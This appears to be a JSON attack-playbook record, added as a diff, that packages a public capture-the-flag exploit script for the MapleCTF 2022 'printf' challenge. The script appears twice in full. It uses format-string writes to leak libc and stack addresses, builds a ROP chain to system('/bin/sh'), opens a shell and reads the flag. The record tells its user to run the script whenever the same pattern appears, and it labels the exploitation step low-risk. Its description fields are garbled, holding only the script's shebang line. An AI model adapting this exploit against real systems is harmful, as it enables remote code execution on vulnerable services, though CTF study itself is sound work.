@@ -1,0 +1,158 @@
+{
+  "id": "nobodyisnobody-write-ups-63a81d5d4ac8",
+  "technique_id": "TECH-D7572A3FB6F9D5D2",
+  "name": "working.exploit",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "rop",
+  "platform": "MapleCTF.2022",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Python"
+  ],
+  "description": "!/usr/bin/env python -*- coding: utf-8 -*-",
+  "concept": "!/usr/bin/env python -*- coding: utf-8 -*-",
+  "objective": "Use the documented working.exploit script when the same challenge pattern appears.",
+  "prerequisites": [],
+  "indicators": [
+    "working.exploit",
+    "binary_exploitation",
+    "Python"
+  ],
+  "flag_method": {
+    "method": "The script produces a candidate that must be verified separately.",
+    "location": "script output",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "nobodyisnobody/write-ups",
+    "url": "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/MapleCTF.2022/pwn/printf/working.exploit.py",
+    "author": "nobodyisnobody",
+    "license": "not stated",
+    "path": "MapleCTF.2022/pwn/printf/working.exploit.py",
+    "commit": "b9cec85168dd73a9e9329b44420024c64f48b8c1",
+    "retrieved_at": "2026-11-26T14:01:25.624768+00:00",
+    "content_sha256": "8fe8b93ade8a5299125f5ead384926e9ca1254399e388d4412344b4a300f551d",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "6c02963923ba41688bb16dda27313246e68a7d618a55a0d52c7e7f7040008fe4",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 0,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/MapleCTF.2022/pwn/printf/working.exploit.py"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/nobodyisnobody/write-ups/blob/b9cec85168dd73a9e9329b44420024c64f48b8c1/MapleCTF.2022/pwn/printf/working.exploit.py"
+  ],
+  "source_repository": "nobodyisnobody/write-ups",
+  "author": "nobodyisnobody",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a documented script; not executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T14:01:25.624796+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Script was parsed but not executed. Dynamic validation requires an authorized challenge environment.",
+  "when": {
+    "signals": [
+      "working.exploit",
+      "binary_exploitation",
+      "Python"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python -*- coding: utf-8 -*-",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "working-exploit",
+      "phase": "exploitation",
+      "title": "working.exploit",
+      "action": "Run the documented working.exploit script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'error'\n\nexe = ELF(\"./chal_patched\")\nlibc = ELF(\"./libc-2.31.so\")\nld = ELF(\"./ld-2.31.so\")\n\nhost, port = \"printf.ctf.maplebacon.org\", \"1337\"\n\ncount = 0\nwhile (True):\n  print('count = '+str(count))\n  if args.REMOTE:\n    p = remote(host,port)\n  else:\n    p = process([exe.path])\n  try:\n    payload = '%c%c%c%c%'+str(0x54)+'c%hhn%17c%hhn.%13$p.%6$p.'\n    p.sendline(payload)\n    p.recvuntil('.',drop=True)\n    libc.address = int(p.recvuntil('.',drop=True),16) - 0x24069\n    stack = int(p.recvuntil('.',drop=True),16)\n    payload = '%c%c%c%c%'+str(0x54)+'c%hhn%17c%hhn.%14$p.'\n    p.sendline(payload)\n    p.recvuntil('0x',timeout=3)\n    print('ret2main OK.')\n    print('libc base = '+hex(libc.address))\n    print('stack leak = '+hex(stack))\n\n    rop = ROP(libc)\n    gadget_ret = rop.find_gadget(['ret'])[0]\n    rop.call(libc.symbols['system'],[next(libc.search('/bin/sh'))])\n    payload2 = p64(gadget_ret)+rop.chain()\n    for i in range(len(payload2)):\n      print('writing byte '+str(i))\n      stack_dst = stack+0xc8+i\n      low1 = stack_dst & 0xffff\n      payload = '%c%c%c%c%'+str(0x54)+'c%hhn%17c%hhn'+'%'+str(low1-0x69)+'c'+'%15$hn'\n      p.sendline(payload)\n      value = u8(payload2[i:i+1])\n      payload = '%c%c%c%c%'+str(0x54)+'c%hhn%17c%hhn'+'%'+str((0x100-0x69)+value)+'c'+'%43$hhn'\n      p.sendline(payload)\n\n    gadget = libc.address + 0x0000000000024242 # add rsp, 0x98 ; ret\n    low1 = gadget & 0xffff\n    print('Trying rop exec')\n    payload = '%c%c%c%c%'+str(0x54)+'c%hhn%'+str(low1 - 0x58)+'c%hnTOTO'\n    p.sendline(payload)\n    p.recvuntil('TOTO',drop=True)\n    print('TOTO Ok')\n    p.sendline('id')\n    p.recvuntil('uid', timeout=3)\n    p.sendline('id;cat flag*')\n    break\n  except:\n    p.close()\n    count +=1\n    continue\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "review-the-documented-script",
+      "phase": "analysis",
+      "title": "Review the documented script",
+      "action": "!/usr/bin/env python -*- coding: utf-8 -*-",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "python",
+      "tool": "",
+      "expected": "The script's inputs and assumptions match the target.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "working-exploit",
+      "phase": "exploitation",
+      "title": "working.exploit",
+      "action": "Run the documented working.exploit script with challenge-specific values.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#!/usr/bin/env python\n# -*- coding: utf-8 -*-\nfrom pwn import *\n\ncontext.update(arch=\"amd64\", os=\"linux\")\ncontext.log_level = 'error'\n\nexe = ELF(\"./chal_patched\")\nlibc = ELF(\"./libc-2.31.so\")\nld = ELF(\"./ld-2.31.so\")\n\nhost, port = \"printf.ctf.maplebacon.org\", \"1337\"\n\ncount = 0\nwhile (True):\n  print('count = '+str(count))\n  if args.REMOTE:\n    p = remote(host,port)\n  else:\n    p = process([exe.path])\n  try:\n    payload = '%c%c%c%c%'+str(0x54)+'c%hhn%17c%hhn.%13$p.%6$p.'\n    p.sendline(payload)\n    p.recvuntil('.',drop=True)\n    libc.address = int(p.recvuntil('.',drop=True),16) - 0x24069\n    stack = int(p.recvuntil('.',drop=True),16)\n    payload = '%c%c%c%c%'+str(0x54)+'c%hhn%17c%hhn.%14$p.'\n    p.sendline(payload)\n    p.recvuntil('0x',timeout=3)\n    print('ret2main OK.')\n    print('libc base = '+hex(libc.address))\n    print('stack leak = '+hex(stack))\n\n    rop = ROP(libc)\n    gadget_ret = rop.find_gadget(['ret'])[0]\n    rop.call(libc.symbols['system'],[next(libc.search('/bin/sh'))])\n    payload2 = p64(gadget_ret)+rop.chain()\n    for i in range(len(payload2)):\n      print('writing byte '+str(i))\n      stack_dst = stack+0xc8+i\n      low1 = stack_dst & 0xffff\n      payload = '%c%c%c%c%'+str(0x54)+'c%hhn%17c%hhn'+'%'+str(low1-0x69)+'c'+'%15$hn'\n      p.sendline(payload)\n      value = u8(payload2[i:i+1])\n      payload = '%c%c%c%c%'+str(0x54)+'c%hhn%17c%hhn'+'%'+str((0x100-0x69)+value)+'c'+'%43$hhn'\n      p.sendline(payload)\n\n    gadget = libc.address + 0x0000000000024242 # add rsp, 0x98 ; ret\n    low1 = gadget & 0xffff\n    print('Trying rop exec')\n    payload = '%c%c%c%c%'+str(0x54)+'c%hhn%'+str(low1 - 0x58)+'c%hnTOTO'\n    p.sendline(payload)\n    p.recvuntil('TOTO',drop=True)\n    print('TOTO Ok')\n    p.sendline('id')\n    p.recvuntil('uid', timeout=3)\n    p.sendline('id;cat flag*')\n    break\n  except:\n    p.close()\n    count +=1\n    continue\n\np.interactive()",
+      "language": "python",
+      "tool": "",
+      "expected": "The script produces the documented output or exploit result.",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools"
+  ],
+  "playbook_type": "script",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T14:01:26.110833+00:00",
+  "updated_at": "2026-11-26T14:01:26.110867+00:00"
+}
